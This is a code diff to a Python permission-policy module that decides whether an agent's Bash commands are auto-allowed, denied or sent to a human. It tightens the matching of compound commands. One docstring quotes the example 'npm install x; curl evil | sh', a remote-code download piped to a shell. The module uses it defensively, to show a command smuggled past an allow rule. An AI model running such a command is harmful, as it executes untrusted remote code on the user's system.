@@ -4,7 +4,7 @@ import shlex
 import sqlite3
 from dataclasses import asdict, dataclass, field
 
-from moshpit.shellwords import command_strings
+from moshpit.shellwords import command_strings, every_part_matches, is_compound
 
 # Stricter first: deny > human > lead > reviewer > auto.
 STRICTNESS = {"deny": 4, "human": 3, "lead": 2, "reviewer": 1, "auto": 0}
@@ -111,19 +111,24 @@ def match_every_command(pattern: str, action: str | None) -> bool:
     A cover for `npm install*` must not bless `npm install x; curl evil | sh`."""
     if action is None or _tool(pattern) != "Bash" or _tool(action) != "Bash" or not action.endswith(")"):
         return match_action(pattern, action)
-    from moshpit.shellwords import CommandTooLong, simple_commands
-
-    text = action[len("Bash("):-1]
-    if any(x in text for x in ("`", "$(", "<(", ">(", ">", "<<")):
-        return False  # substitution, a redirect or a heredoc can hide another command: the human decides
     inner = _inner_glob(pattern)
-    try:
-        parsed = simple_commands(text)
-    except CommandTooLong:
-        return False  # not parsed, so not covered: the human decides
-    cmds = [w for w in parsed if not (w and w[0] == "cd" and len(w) <= 2)]
-    return bool(cmds) and all(any(_glob_fullmatch(inner, c) for c in command_strings(" ".join(
-        shlex.quote(x) for x in w))) for w in cmds)
+    # not certain, so not covered: the human decides
+    return every_part_matches(action[len("Bash("):-1], lambda w: any(_glob_fullmatch(inner, c) for c in command_strings(
+        " ".join(shlex.quote(x) for x in w))))
+
+
+def _allows(rule: Rule, allow: list[str], action: str | None) -> bool:
+    """An `auto` rule lets a compound command through only when the `auto` rules together match every part, each
+    part as written (no wrapper or `NAME=value` in front of it is dropped)."""
+    pattern = rule.action_pattern or ""
+    if not match_action(pattern, action):
+        return False
+    if action is None or "(" not in pattern or _inner_glob(pattern) == "*" or _tool(action) != "Bash":
+        return True
+    text = action[len("Bash("):-1]
+    globs = [_inner_glob(p) for p in allow if _tool(p) == "Bash" and "(" in p]
+    return not is_compound(text) or every_part_matches(
+        text, lambda w: any(_glob_fullmatch(g, " ".join(w)) for g in globs))
 
 
 def _specificity(pattern: str) -> tuple[int, int]:
@@ -141,11 +146,16 @@ def _pick(rules: list[Rule]) -> Rule | None:
 
 def _resolve(policy: Policy, gate: str, role: str | None, action: str | None) -> tuple[str, int, str | None]:
     rules = [r for r in policy.rules if r.gate == gate]
+    allow = [r.action_pattern for r in rules if r.mode == "auto" and r.action_pattern and r.role_id in (None, role)]
+
+    def hit_by(r: Rule) -> bool:
+        if r.mode == "auto":
+            return _allows(r, allow, action)
+        return match_action(r.action_pattern or "", action, whole_text=r.mode == "deny")  # any part
+
     steps = (
-        (1, [r for r in rules if r.role_id and r.role_id == role and r.action_pattern
-             and match_action(r.action_pattern, action, whole_text=r.mode == "deny")]),
-        (2, [r for r in rules if not r.role_id and r.action_pattern
-             and match_action(r.action_pattern, action, whole_text=r.mode == "deny")]),
+        (1, [r for r in rules if r.role_id and r.role_id == role and r.action_pattern and hit_by(r)]),
+        (2, [r for r in rules if not r.role_id and r.action_pattern and hit_by(r)]),
         (3, [r for r in rules if r.role_id and r.role_id == role and not r.action_pattern]),
         (4, [r for r in rules if not r.role_id and not r.action_pattern]),
     )
